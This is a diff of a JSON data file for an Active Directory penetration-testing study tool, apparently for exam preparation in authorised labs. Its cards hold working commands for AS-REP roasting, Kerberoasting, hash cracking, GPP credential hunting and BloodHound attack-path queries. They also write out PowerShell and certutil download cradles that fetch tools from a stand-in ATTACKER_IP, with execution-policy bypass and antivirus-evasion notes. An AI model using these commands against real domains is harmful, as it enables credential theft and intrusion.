-   {
-    "cmd": "impacket-GetNPUsers domain.local/ -usersfile users.txt -dc-ip $DC_IP -no-pass",
-    "explanation": "AS-REP roasting against that user list: accounts with pre-auth disabled hand out a crackable hash with no credential at all",
-    "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
-   }
-  ],
-  "expected": "GetUserSPNs prints a table of ServicePrincipalName, Name, MemberOf and PasswordLastSet, or \"No entries found!\". The export reports how many users it wrote. GetNPUsers then prints either $krb5asrep$ hashes, or one line per account explaining why not — \"doesn't have UF_DONT_REQUIRE_PREAUTH set\" for normal accounts and KDC_ERR_CLIENT_REVOKED for disabled ones such as Guest and krbtgt.",
-  "interpretation": "GetUserSPNs enumerates SPNs registered on USER accounts only, and that is the point: user-account passwords are human-chosen and crackable. Computer accounts also hold SPNs, but their passwords are 120-character machine-generated values, so roasting them is not worthwhile — do not confuse the two. A registered SPN proves only that the SPN is registered in AD; it does not prove the service is currently running or reachable, so confirm with a port scan before treating it as a live target. KDC_ERR_CLIENT_REVOKED is not a failure on your part — it means that account is disabled, which is normal for Guest, DefaultAccount and krbtgt. An empty result here is a genuine, complete finding: this domain has no conventional service accounts to roast. Mark it \"Complete — no findings\" and move on, rather than re-running the command with different tools.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "SPN or AS-REP hashes obtained — hand them to hashcat and record the result. Record it in Evidence."
-   },
-   {
-    "set": "done_none",
-    "when": "Command ran cleanly and no user accounts carry SPNs / no accounts lack pre-auth — the check is COMPLETE."
-   },
-   {
-    "set": "blocked",
-    "when": "KRB_AP_ERR_SKEW or principal-unknown errors — fix time sync and name resolution in step 3 first. Note what is missing, and come back when you have it."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --kerberoasting kerb.out",
-    "explanation": "Finds and roasts SPN accounts in one step, writing hashes to a file"
-   },
-   {
-    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --asreproast asrep.out",
-    "explanation": "AS-REP roasting driven from your validated credential instead of a username list"
-   },
-   {
-    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(&(objectClass=user)(servicePrincipalName=*))' sAMAccountName servicePrincipalName",
-    "explanation": "Raw LDAP view of user-account SPNs — note the objectClass=user filter that excludes computers"
-   },
-   {
-    "cmd": "hashcat -m 13100 kerb.out /usr/share/wordlists/rockyou.txt",
-    "explanation": "Cracks Kerberoast (TGS-REP) hashes. AS-REP hashes are mode 18200."
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – AD Methodology",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
-   },
-   {
-    "label": "The Hacker Recipes",
-    "url": "https://www.thehacker.recipes/ad/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "Impacket",
-    "url": "https://github.com/fortra/impacket"
-   },
-   {
-    "label": "PowerSploit / PowerUp",
-    "url": "https://github.com/PowerShellMafia/PowerSploit"
-   }
-  ],
-  "guides": [
-   {
-    "label": "Deep Dive into Kerberoasting",
-    "url": "https://www.hackingarticles.in/deep-dive-into-kerberoasting-attack/"
-   }
-  ],
-  "scope": "domain",
-  "kind": "check",
-  "priority": 5,
-  "seeAlso": null
- },
- {
-  "id": "v3-ade-7",
-  "phase": "AD Set: 5 Find next host",
-  "env": "kali",
-  "title": "Conditional: Group Policy and SYSVOL secrets",
-  "objective": "Find credentials left in Group Policy, and GPOs you can modify.",
+  "env": "windows",
+  "title": "Windows-host enumeration from a foothold",
+  "objective": "Enumerate the domain from inside, using the access a Windows session gives you that a remote Kali tool cannot.",
   "conditional": {
-   "when": "you can read SYSVOL, or BloodHound shows a writable GPO. Skip it if SYSVOL is unreadable."
+   "when": "you already hold an interactive session on an authorised lab Windows host. There is nothing to do here until then."
   },
-  "description": "The high-value, low-effort part is the GPP cpassword check — an AES key Microsoft published, so any cpassword you find is trivially decryptable.",
+  "description": "PowerView run on the host, in your session, sees sessions and tokens that remote collection misses. Pick how you are on the box: evil-winrm keeps one loaded session, a cmd reverse shell needs each query wrapped in powershell -c, RDP gets its own PowerShell window. SharpView.exe is not staged in ~/evil, so it is not on this card.",
   "prereqs": [
+   {
+    "text": "An interactive shell on an authorised lab Windows host"
+   },
    {
     "text": "Credential validated (step 4)",
     "need": "cred"
-   },
-   {
-    "text": "SYSVOL readable on the DC (step 6)",
-    "need": "dc"
    }
   ],
   "commands": [
    {
-    "cmd": "nxc smb $DC_IP -u user -p 'password' -d domain.local -M gpp_autologin -M gpp_password",
-    "explanation": "Hunts both GPP autologon credentials and cpassword values in SYSVOL"
+    "cmd": "cp /usr/share/windows-resources/powersploit/Recon/PowerView.ps1 ~/evil/ && cd ~/evil && python3 -m http.server 8081",
+    "explanation": "On Kali: PowerView into ~/evil and serve it",
+    "section": "KALI",
+    "env": "kali"
+   },
+   {
+    "cmd": "IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerView.ps1')",
+    "explanation": "Load PowerView into the evil-winrm session once, straight from Kali, then run the bare cmdlets below. Defender / AMSI may block it: the error names AMSI or 'malicious content' - then SharpHound from the BloodHound card is the fallback",
+    "section": "LOAD",
+    "route": "PowerShell (evil-winrm)"
+   },
+   {
+    "cmd": "upload PowerView.ps1 C:/Windows/Temp/PowerView.ps1",
+    "explanation": "evil-winrm's own upload (run from ~/evil), when the download is blocked",
+    "section": "LOAD",
+    "route": "PowerShell (evil-winrm)",
+    "fallback": true,
+    "useWhen": "the IEX download is blocked"
+   },
+   {
+    "cmd": ". C:\\Windows\\Temp\\PowerView.ps1",
+    "explanation": "Dot-source the uploaded copy into the session",
+    "section": "LOAD",
+    "route": "PowerShell (evil-winrm)",
+    "fallback": true,
+    "useWhen": "you uploaded it instead"
    }
   ],
-  "expected": "A decrypted credential, or no output. No output means SYSVOL held no GPP secrets.",
-  "interpretation": "A recovered cpassword is a working credential — validate it (step 4) and then re-run the workflow from step 4 as that identity. No GPP secrets is the common case on a patched domain and is a complete check. Writable GPO permissions are an escalation route, but confirm them in BloodHound rather than inferring from file ACLs.",
+  "expected": "PowerView loads with no output, then each cmdlet returns objects. An error about execution policy means the -ep bypass was dropped.",
+  "interpretation": "Treat what you see here as authoritative for the current host and session, and as a useful cross-check for the LDAP inventory from step 7. If Defender removes PowerView.ps1 on write, run it from memory with the download-string form in Alternatives. Findings here feed back into step 13.",
   "decision": [
    {
     "set": "done_find",
-    "when": "A credential recovered from Group Policy - validate it, record it in Evidence, then spray it across the set.",
-    "next": "v3-ad-newcred-loop"
-   },
-   {
-    "set": "done_none",
-    "when": "SYSVOL searched, no GPP secrets present — check complete."
+    "when": "Enumerated from the foothold and new objects or ACLs recorded. Record it in Evidence, then: Escalate to local admin on the foothold host."
    },
    {
     "set": "na",
-    "when": "SYSVOL not readable with the credentials you hold. Nothing to do here on this box."
+    "when": "No Windows foothold yet — revisit after initial access. Nothing to do here on this box."
+   },
+   {
+    "set": "done_none",
+    "when": "Everything on this card was tried and the host gives nothing back. COMPLETE.",
+    "next": "v3-ade-5"
    },
    {
     "set": "review",
     "when": "The check could not complete - refused, timed out, or the service is bound to localhost. Come back after a foothold, a credential or a tunnel."
    }
   ],
+  "install": "PowerView ships with Kali at /usr/share/windows-resources/powersploit/Recon/PowerView.ps1 but must be transferred to the target. SharpView is a separate compiled .NET port and is not in Kali — download a release build yourself.",
   "alternatives": [
    {
-    "cmd": "grep -rniE 'cpassword' ./SYSVOL/ 2>/dev/null",
-    "explanation": "Manual search of a SYSVOL copy you already downloaded in step 6"
+    "cmd": "Get-DomainUser -Properties samaccountname,description | fl",
+    "explanation": "User inventory with descriptions - passwords get written in description fields",
+    "section": "ENUMERATE",
+    "route": "PowerShell (evil-winrm)"
    },
    {
-    "cmd": "gpp-decrypt '<cpassword-value>'",
-    "explanation": "Decrypts a cpassword string you found by hand"
+    "cmd": "Get-DomainGroupMember 'Domain Admins' -Recurse",
+    "explanation": "CURRENT membership of Domain Admins, nested groups expanded",
+    "section": "ENUMERATE",
+    "route": "PowerShell (evil-winrm)"
+   },
+   {
+    "cmd": "Find-InterestingDomainAcl -ResolveGUIDs | ? {$_.ActiveDirectoryRights -match 'GenericAll|GenericWrite|WriteDacl|WriteOwner'} | select ObjectDN,IdentityReferenceName,ActiveDirectoryRights",
+    "explanation": "Abusable ACLs across the domain - the 6 Spray & Paths ACL card acts on them",
+    "section": "ENUMERATE",
+    "route": "PowerShell (evil-winrm)"
+   },
+   {
+    "cmd": "Find-DomainShare -CheckShareAccess",
+    "explanation": "Shares reachable from this host that you can actually read",
+    "section": "ENUMERATE",
+    "route": "PowerShell (evil-winrm)"
+   },
+   {
+    "cmd": "Find-LocalAdminAccess",
+    "explanation": "Hosts where this account is local admin - your next foothold",
+    "section": "ENUMERATE",
+    "route": "PowerShell (evil-winrm)"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "A cmd reverse shell has no PowerShell session to keep PowerView loaded in, so every query is one powershell -c that downloads and runs. Never start a bare interactive powershell here: it hangs the shell",
+    "section": "LOAD",
+    "route": "cmd (rev shell)"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerView.ps1'); Get-DomainUser -Properties samaccountname,description | fl\"",
+    "explanation": "User inventory with descriptions - passwords get written in description fields",
+    "section": "ENUMERATE",
+    "route": "cmd (rev shell)"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerView.ps1'); Get-DomainGroupMember 'Domain Admins' -Recurse\"",
+    "explanation": "CURRENT membership of Domain Admins, nested groups expanded",
+    "section": "ENUMERATE",
+    "route": "cmd (rev shell)"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerView.ps1'); Find-InterestingDomainAcl -ResolveGUIDs | ? {$_.ActiveDirectoryRights -match 'GenericAll|GenericWrite|WriteDacl|WriteOwner'} | select ObjectDN,IdentityReferenceName,ActiveDirectoryRights\"",
+    "explanation": "Abusable ACLs across the domain - the 6 Spray & Paths ACL card acts on them",
+    "section": "ENUMERATE",
+    "route": "cmd (rev shell)"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerView.ps1'); Find-DomainShare -CheckShareAccess\"",
+    "explanation": "Shares reachable from this host that you can actually read",
+    "section": "ENUMERATE",
+    "route": "cmd (rev shell)"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerView.ps1'); Find-LocalAdminAccess\"",
+    "explanation": "Hosts where this account is local admin - your next foothold",
+    "section": "ENUMERATE",
+    "route": "cmd (rev shell)"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil), open a PowerShell window",
+    "section": "LOAD",
+    "route": "RDP",
+    "env": "kali"
+   },
+   {
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
+    "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil",
+    "section": "LOAD",
+    "route": "RDP",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "Remmina is not set up"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\PowerView.ps1 C:\\Windows\\Temp\\PowerView.ps1",
+    "explanation": "Pull it over the RDP share",
+    "section": "LOAD",
+    "route": "RDP"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/PowerView.ps1 C:\\Windows\\Temp\\PowerView.ps1",
+    "explanation": "Over HTTP instead",
+    "section": "LOAD",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked"
+   },
+   {
+    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\PowerView.ps1 (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the copy failed or Defender ate it",
+    "section": "LOAD",
+    "route": "RDP"
+   },
+   {
+    "cmd": "powershell -ep bypass",
+    "explanation": "In the RDP PowerShell window only (an interactive shell is fine here, never in evil-winrm)",
+    "section": "LOAD",
+    "route": "RDP"
+   },
+   {
+    "cmd": ". C:\\Windows\\Temp\\PowerView.ps1",
+    "explanation": "Dot-source it, then run the queries",
+    "section": "LOAD",
+    "route": "RDP"
+   },
+   {
+    "cmd": "Get-DomainUser -Properties samaccountname,description | fl",
+    "explanation": "User inventory with descriptions - passwords get written in description fields",
+    "section": "ENUMERATE",
+    "route": "RDP"
+   },
+   {
+    "cmd": "Get-DomainGroupMember 'Domain Admins' -Recurse",
+    "explanation": "CURRENT membership of Domain Admins, nested groups expanded",
+    "section": "ENUMERATE",
+    "route": "RDP"
+   },
+   {
+    "cmd": "Find-InterestingDomainAcl -ResolveGUIDs | ? {$_.ActiveDirectoryRights -match 'GenericAll|GenericWrite|WriteDacl|WriteOwner'} | select ObjectDN,IdentityReferenceName,ActiveDirectoryRights",
+    "explanation": "Abusable ACLs across the domain - the 6 Spray & Paths ACL card acts on them",
+    "section": "ENUMERATE",
+    "route": "RDP"
+   },
+   {
+    "cmd": "Find-DomainShare -CheckShareAccess",
+    "explanation": "Shares reachable from this host that you can actually read",
+    "section": "ENUMERATE",
+    "route": "RDP"
+   },
+   {
+    "cmd": "Find-LocalAdminAccess",
+    "explanation": "Hosts where this account is local admin - your next foothold",
+    "section": "ENUMERATE",
+    "route": "RDP"
    }
   ],
   "links": [
@@ -21480,350 +22066,115 @@
     "url": "https://github.com/PowerShellMafia/PowerSploit"
    },
    {
-    "label": "NetExec",
-    "url": "https://github.com/Pennyw0rth/NetExec"
-   }
-  ],
-  "scope": "domain",
-  "kind": "check",
-  "priority": 6,
-  "seeAlso": null
- },
- {
-  "id": "v3-ad-1",
-  "phase": "AD Set: 5 Find next host",
-  "env": "kali",
-  "title": "BloodHound collection and relationship analysis",
-  "objective": "Collect the domain graph and read the shortest path from what you hold to Domain Admin.",
-  "description": "Moved early: ten minutes in the graph routinely saves an hour of guessing which host to attack next. Collect as your validated user, then re-collect later as any account you gain.",
-  "prereqs": [
-   {
-    "text": "Credential validated (step 4)",
-    "need": "cred"
-   },
-   {
-    "text": "DC reachable by name and clock synced (step 3)",
-    "need": "dc"
-   }
-  ],
-  "commands": [
-   {
-    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip",
-    "explanation": "Collects the graph from Kali and writes a zip ready to upload",
-    "section": "FROM KALI"
-   },
-   {
-    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d <DOMAIN> -ns <DC_IP> --dns-tcp -c All --zip",
-    "explanation": "--dns-tcp is what makes collection work through a tunnel: DNS over UDP does not survive a SOCKS pivot",
-    "section": "FROM KALI",
-    "fallback": true,
-    "useWhen": "you collect through a tunnel - DNS over UDP does not survive it"
-   },
-   {
-    "cmd": "bloodhound-ce-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip",
-    "explanation": "CE-specific collector, if your distribution ships it separately from bloodhound-python",
-    "section": "FROM KALI",
-    "fallback": true,
-    "useWhen": "your distribution ships the CE collector separately"
-   },
-   {
-    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
-    "explanation": "Re-collect only the host-dependent methods after you gain admin somewhere",
-    "section": "FROM KALI",
-    "fallback": true,
-    "useWhen": "you gained admin somewhere - re-collect the host-dependent data"
-   }
-  ],
-  "expected": "Progress lines per collection method, then a zip such as 20261125_bloodhound.zip. Some methods reporting partial or failed collection is normal for a non-privileged account.",
-  "interpretation": "-c All asks for every collection method; it does not guarantee you receive every relationship. As an ordinary domain user you reliably get objects, group memberships, ACLs and trusts, while session and local-group data depend on remote access to each host and will often be incomplete. Collecting again with higher privileges improves more than sessions and local admins — it can also expose LAPS readability, GMSA password reads, certificate templates and ACLs your first pass could not see. So treat an early graph as a partial map and re-collect after every privilege gain. Load the zip, then mark your own user as Owned before reading any path.\n\nNot taught in PEN-200. This tool does not appear in the reviewed course text, so it is not part of the official method - but it is not on the prohibited list either, and the prohibited list is specific. Treat it as allowed and your judgement, know the course-taught equivalent in case you ever need to justify it, and do not let it be the only way you know how to do this.\n\nTwo results you must not read as negatives. Get-NetSession returns nothing on Windows 10 1709 and Server 2019 and later unless you are already an administrator, so an empty session list is a permissions answer, not an absence of sessions. PsLoggedon needs the Remote Registry service running for the same reason. And the graph is a snapshot: collect again after every new user or host, and mark owned principals, or the shortest path it draws is the one that was true an hour ago.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Graph collected, uploaded, and a path to higher privilege identified. Record it in Evidence, then: Consolidate findings and decide the next move."
-   },
-   {
-    "set": "done_none",
-    "when": "Graph collected and analysed, and no path exists from your current account — re-collect after the next credential."
-   },
-   {
-    "set": "blocked",
-    "when": "Collection fails against the DC — check name resolution, clock skew and that LDAP is reachable."
-   }
-  ],
-  "install": "BloodHound CE and legacy BloodHound are different products with different ingestors and are not interchangeable. CE (current) runs as a web app and ingests the zip through its own UI; legacy BloodHound 4.x is a desktop app backed by neo4j. Check which one you have before collecting.",
-  "alternatives": [
-   {
-    "cmd": "",
-    "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
-    "section": "FROM KALI",
-    "route": "RDP",
-    "env": "kali",
-    "fallback": true,
-    "useWhen": "Kali cannot reach the DC, or you need session data a remote collector cannot get - collect on the box",
-    "step": true
-   },
-   {
-    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
-    "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil",
-    "section": "FROM KALI",
-    "route": "RDP",
-    "env": "kali",
-    "fallback": true,
-    "useWhen": "Remmina is not set up"
-   },
-   {
-    "cmd": "copy \\\\tsclient\\evil\\SharpHound.exe C:\\Windows\\Temp\\sh.exe",
-    "explanation": "On the box: SharpHound from the shared drive",
-    "section": "FROM KALI",
-    "route": "RDP",
-    "fallback": true,
-    "env": "windows"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/SharpHound.exe C:\\Windows\\Temp\\sh.exe",
-    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
-    "section": "FROM KALI",
-    "route": "RDP",
-    "fallback": true,
-    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil",
-    "env": "windows"
-   },
-   {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/SharpHound.exe -OutFile C:\\Windows\\Temp\\sh.exe\"",
-    "explanation": "The PowerShell form",
-    "section": "FROM KALI",
-    "route": "RDP",
-    "fallback": true,
-    "env": "windows"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/SharpHound.exe C:\\Windows\\Temp\\sh.exe",
-    "explanation": "SharpHound from ~/evil (python3 -m http.server 8081 on Kali)",
-    "section": "FROM KALI",
-    "route": [
-     "cmd (rev shell)",
-     "PowerShell (evil-winrm)"
-    ],
-    "fallback": true,
-    "env": "windows"
-   },
-   {
-    "section": "FROM KALI",
-    "fallback": true,
-    "cmd": "curl http://ATTACKER_IP:8081/SharpHound.exe -o C:\\Windows\\Temp\\sh.exe",
-    "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl",
-    "route": [
-     "cmd (rev shell)"
-    ]
-   },
-   {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/SharpHound.exe -OutFile C:\\Windows\\Temp\\sh.exe\"",
-    "explanation": "The PowerShell form",
-    "section": "FROM KALI",
-    "route": [
-     "cmd (rev shell)"
-    ],
-    "fallback": true,
-    "useWhen": "certutil is blocked or Defender deleted the file",
-    "env": "windows"
-   },
-   {
-    "section": "FROM KALI",
-    "fallback": true,
-    "useWhen": "certutil is blocked or Defender deleted the file",
-    "cmd": "iwr http://ATTACKER_IP:8081/SharpHound.exe -OutFile C:\\Windows\\Temp\\sh.exe",
-    "explanation": "evil-winrm is PowerShell: iwr natively (curl there is an alias for Invoke-WebRequest, not curl.exe)",
-    "route": [
-     "PowerShell (evil-winrm)"
-    ],
-    "env": "windows"
-   },
-   {
-    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\sh.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
-    "section": "FROM KALI",
-    "fallback": true
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\sh.exe -c All",
-    "explanation": "Run it - the zip lands in the current directory",
-    "section": "FROM KALI",
-    "note": "Match the SharpHound version to your BloodHound version: CE and legacy need different builds.",
-    "fallback": true,
-    "env": "windows"
-   },
-   {
-    "cmd": "powershell -ep bypass -c \"Import-Module .\\Sharphound.ps1; Invoke-BloodHound -CollectionMethod All -OutputDirectory C:\\Users\\Public\\ -OutputPrefix audit\"",
-    "explanation": "Collect from the host itself, which is the course method and the only one that works without a route back to Kali",
-    "section": "FROM KALI",
-    "fallback": true,
-    "useWhen": "you have Sharphound.ps1 on the box instead of the EXE",
-    "env": "windows"
-   },
-   {
-    "cmd": "powershell -ep bypass -c \"Import-Module .\\PowerView.ps1; Find-LocalAdminAccess; Get-NetSession -ComputerName <HOST>\"",
-    "explanation": "Where your user is already a local admin, and who is logged on. Neither needs BloodHound",
-    "section": "FROM KALI",
-    "fallback": true,
-    "useWhen": "BloodHound is not up yet - find local admin access and sessions with PowerView",
-    "env": "windows"
-   },
-   {
-    "cmd": "sudo docker compose -f /opt/bloodhound/docker-compose.yml up -d",
-    "explanation": "BloodHound CE: starts the stack, then browse http://localhost:8080 and upload the zip under Administration → File Ingest",
-    "note": "CE path. Default credential is admin with a password printed in the container log on first run.",
-    "section": "ANALYSE"
-   },
-   {
-    "cmd": "neo4j console   # then, in another terminal: bloodhound",
-    "explanation": "LEGACY BloodHound 4.x only: start neo4j, launch the desktop GUI, drag the zip in",
-    "note": "Legacy path. Do not mix legacy zips into CE or vice versa.",
-    "section": "ANALYSE",
-    "fallback": true,
-    "useWhen": "you run legacy BloodHound 4.x, not CE"
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – AD Methodology",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
-   },
-   {
-    "label": "The Hacker Recipes",
-    "url": "https://www.thehacker.recipes/ad/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "BloodHound CE",
-    "url": "https://github.com/SpecterOps/BloodHound"
-   },
-   {
-    "label": "SharpHound",
-    "url": "https://github.com/SpecterOps/SharpHound"
-   },
-   {
-    "label": "BloodHound.py",
-    "url": "https://github.com/dirkjanm/BloodHound.py"
-   },
-   {
-    "label": "BloodHound custom queries",
-    "url": "https://github.com/CompassSecurity/BloodHoundQueries"
+    "label": "SharpView",
+    "url": "https://github.com/tevora-threat/SharpView"
    }
   ],
   "guides": [
    {
-    "label": "AD Attack Lab: Kerberoast + BloodHound",
-    "url": "https://medium.com/@shourya.kakkar/building-an-active-directory-attack-lab-kerberoasting-bloodhound-credential-guard-a-hands-on-e7c5db1e7cdd"
+    "title": "What PowerView is & how to load it",
+    "text": "PowerView is a PowerShell AD-recon toolkit (part of PowerSploit / Empire). It runs ONLY on a compromised domain-joined Windows host, never from Kali. Keep it in your ~/evil tool folder (it ships with Kali at /usr/share/windows-resources/powersploit/Recon/PowerView.ps1). Transfer it like any ~/evil tool: off the RDP share (\\\\tsclient\\evil\\) or over HTTP from ~/evil. Then `powershell -ep bypass` and DOT-SOURCE it `. .\\PowerView.ps1` (NOT Import-Module — the .ps1 isn't a real module). Or load it straight into memory with the IEX cradle (better against AV)."
    },
    {
-    "label": "AD Enumeration: BloodHound",
-    "url": "https://www.hackingarticles.in/active-directory-enumeration-bloodhound/"
-   },
-   {
-    "label": "AD Enum with BloodHound-Python",
-    "url": "https://www.hackingarticles.in/active-directory-enumeration-with-bloodhound-python/"
+    "title": "Do you even need PowerView on the exam?",
+    "text": "Most of PowerView's queries (users, groups, ACLs, trusts, delegation, computers) are covered from Kali by `nxc ldap` modules and BloodHound — no Windows shell required. Use those first. PowerView/SharpView earn their place when you already have an interactive Windows shell and want to enumerate from inside the host (e.g. Find-DomainShare, live ACL checks)."
    }
   ],
-  "scope": "domain",
   "kind": "check",
-  "priority": 7,
+  "priority": 9,
   "seeAlso": null,
   "workflow": true,
-  "pickerLabel": "I am on the box via",
-  "pickerAll": "show all",
   "routeOrder": [
    "cmd (rev shell)",
    "PowerShell (evil-winrm)",
    "RDP"
-  ]
+  ],
+  "pickerLabel": "I am on the box via",
+  "pickerAll": "show all"
  },
  {
-  "id": "v4-ad-ref-bhqueries",
+  "id": "v4-ad-10-review",
   "phase": "AD Set: 5 Find next host",
   "env": "either",
-  "title": "BloodHound queries — attack-path reference",
-  "objective": "Ask the collected graph the questions that matter, instead of clicking around it.",
-  "description": "These are Cypher queries for the BloodHound search bar. They fill with your active domain, so copy them straight out. Collection itself is main workflow step 9.",
+  "title": "Consolidate findings and decide the next move",
+  "objective": "Stop enumerating. Establish what you actually know, what is still assumed, and what the single best next action is.",
+  "description": "A review gate, not a command. The failure mode this phase exists to prevent is enumerating in circles while an obvious path sits unread in your own notes.",
   "prereqs": [
    {
-    "text": "A collected graph loaded into BloodHound (step 9)",
-    "need": "domain"
+    "text": "Steps 1–9 either completed or consciously marked not applicable"
    }
   ],
   "commands": [
    {
-    "cmd": "MATCH (n:User),(m:Group {name:'DOMAIN ADMINS@DOMAIN.LOCAL'}),p=shortestPath((n)-[*1..]->(m)) RETURN p",
-    "explanation": "Shortest path from any user to Domain Admins — the headline question"
-   },
-   {
-    "cmd": "MATCH p=(u:User {owned:true})-[*1..]->(g:Group {name:'DOMAIN ADMINS@DOMAIN.LOCAL'}) RETURN p",
-    "explanation": "Paths from accounts you have marked Owned — the ones you can actually walk today"
+    "cmd": "",
+    "explanation": "Open the ◈ Findings page and read the AD overview. Hosts, DC, services, validated credentials, accessible resources and outstanding checks in one view",
+    "step": true
    }
   ],
-  "expected": "A rendered graph, or an empty result if no such path exists from the nodes in your collection.",
-  "interpretation": "An empty path result does not prove no path exists — it proves none exists in the data you collected, which as a plain domain user is incomplete (see step 9). Re-collect after each privilege gain and ask again. Mark every account you obtain as Owned, or the owned-node queries stay empty.",
+  "expected": "A clear statement you can say out loud: which hosts exist, which is the DC, which credentials are validated where, what you can read, and which checks returned nothing.",
+  "interpretation": "Separate confirmed facts from assumptions. \"The credential works on the DC\" is confirmed if you saw a [+]. \"This service account is privileged\" is an assumption until you have read the group membership. Anything unverified either becomes a check you run now, or an assumption you write down and stop relying on. If every check is complete and nothing points forward, go to step 11 for the conditional checks, then step 13.",
   "decision": [
    {
     "set": "done_find",
-    "when": "An attack path identified and recorded."
+    "when": "A specific next action identified, with the evidence behind it recorded. Record it in Evidence."
+   },
+   {
+    "set": "review",
+    "when": "No path forward yet — work step 11, then re-read this page."
    },
    {
     "set": "done_none",
-    "when": "Queries run against a current graph and no path exists yet."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "MATCH (u:User {hasspn:true}) RETURN u.name,u.serviceprincipalnames",
-    "explanation": "Kerberoastable user accounts, per the graph"
-   },
-   {
-    "cmd": "MATCH (u:User {dontreqpreauth:true}) RETURN u.name",
-    "explanation": "AS-REP roastable accounts"
-   },
-   {
-    "cmd": "MATCH (c:Computer {unconstraineddelegation:true}) RETURN c.name",
-    "explanation": "Hosts with unconstrained delegation"
-   },
-   {
-    "cmd": "MATCH p=(u:User)-[:CanPSRemote|CanRDP]->(c:Computer) RETURN u.name,c.name",
-    "explanation": "Who can get an interactive session where — your lateral-movement map"
-   },
-   {
-    "cmd": "MATCH p=(u:User)-[:MemberOf*1..]->(g:Group)-[:GenericAll|GenericWrite|Owns|WriteDacl|WriteOwner|ForceChangePassword]->(t) RETURN p",
-    "explanation": "Abusable ACL edges reachable through group membership"
+    "when": "Everything on this card was tried and the host gives nothing back. COMPLETE."
    }
   ],
   "tools": [],
   "links": [],
   "scope": "domain",
-  "kind": "reference",
-  "seeAlso": null,
-  "priority": 8
+  "kind": "check",
+  "priority": 10,
+  "alternatives": [
+   {
+    "cmd": "searchmap --xml scans/targeted-$IP.xml --format atlas -o scans/box.atlas.json",
+    "explanation": "Before any domain trick: every version you saw across the set through searchmap and searchsploit, and default credentials on every login. On the exam the way in is a default or a known CVE far more often than an AD attack - be on point with this, not with the exotic cards"
+   }
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-ad-newcred-loop",
   "phase": "AD Set: 5 Find next host",
-  "title": "New cred? Do this first — spray + BloodHound consult",
